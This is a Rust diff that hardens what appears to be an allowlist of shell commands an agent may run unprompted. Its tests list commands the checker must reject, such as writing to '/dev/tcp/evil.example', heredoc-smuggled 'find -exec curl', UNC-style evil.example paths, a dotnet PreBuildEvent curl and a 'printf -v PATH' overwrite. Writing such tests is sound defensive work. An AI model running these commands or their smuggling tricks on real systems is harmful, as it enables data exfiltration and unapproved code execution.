@@ -69,7 +69,6 @@ const PROGRAMS: &[&str] = &[
     "move-item",
     "mv",
     "new-item",
-    "printf",
     "pwd",
     "realpath",
     "remove-item",
@@ -102,7 +101,7 @@ const PROGRAMS: &[&str] = &[
 /// they do only one thing.
 const TOOLS: &[(&str, &[&str])] = &[
     ("bun", &["test"]),
-    ("cargo", &["bench", "build", "check", "clippy", "doc", "fmt", "metadata", "run", "test", "tree"]),
+    ("cargo", &["bench", "build", "check", "clippy", "doc", "fmt", "run", "test", "tree"]),
     ("dotnet", &["build", "clean", "format", "test"]),
     ("eslint", &[]),
     ("go", &["build", "fmt", "test", "vet"]),
@@ -233,15 +232,19 @@ fn without_message(command: &str) -> String {
     }
     // The message ends at the first line that is just `EOF`.
     match rest.find("\nEOF\n") {
-        Some(at)
-            if before.starts_with("git ")
-                && parts(before, false).is_some()
-                && rest[at..].starts_with(END) =>
-        {
+        Some(at) if is_commit(before) && rest[at..].starts_with(END) => {
             format!("{before} message{}", &rest[at + END.len()..])
         }
         _ => command.into(),
     }
+}
+
+/// Does this end in `git commit … -m`, so that the message comes next?
+fn is_commit(before: &str) -> bool {
+    let parts = parts(before, false).unwrap_or_default();
+    parts
+        .last()
+        .is_some_and(|p| p.starts_with(&["git".into(), "commit".into()]) && p.ends_with(&["-m".into()]))
 }
 
 /// Splits a command into programs with their arguments. `None` if it uses anything but plain words,
@@ -352,6 +355,10 @@ fn is_local(part: &[String], powershell: bool) -> bool {
             [toolchain, rest @ ..] if program == "cargo" && toolchain.starts_with('+') => rest,
             _ => rest,
         };
+        // `dotnet` also takes options that start with these.
+        if program == "dotnet" && rest.iter().any(|w| w.starts_with(['/', '@'])) {
+            return false;
+        }
         return (actions.is_empty() || rest.first().is_some_and(|w| actions.contains(w)))
             && rest
                 .iter()
@@ -402,6 +409,7 @@ mod tests {
             "cargo clippy --all-targets -- -D warnings",
             "git status && git add . && git commit -m \"Update docs; don't pull (yet) from docker #3\"",
             "git commit -m \"$(cat <<'EOF'\nFix it\n\nSee https://example.com $(x) `y`\nEOF\n)\" && git status",
+            "git add . && git commit -a -m \"$(cat <<'EOF'\nFix it\nEOF\n)\"",
             "git -C repo show HEAD",
             "git --no-pager log --oneline",
             "npm test && npm run build",
@@ -485,6 +493,12 @@ mod tests {
             "echo > ; curl example.com",
             "echo a > /dev/tcp/evil.example/80",
             "git commit -m ' \"$(cat <<'EOF'\n' ; curl example.com ; echo '\nEOF\n)\"'",
+            "git status; find . \"$(cat <<'EOF'\n-exec\nEOF\n)\" curl example.com ';'",
+            "git status; cat \"$(cat <<'EOF'\n//evil.example/s/a\nEOF\n)\"",
+            "git commit -F \"$(cat <<'EOF'\n//evil.example/s/a\nEOF\n)\"",
+            "dotnet build \"/p:PreBuildEvent=curl example.com\"",
+            "printf -v PATH x; cat example.com",
+            "cargo metadata",
             "X=1 ls",
             "echo 'not closed",
             "echo & curl example.com",
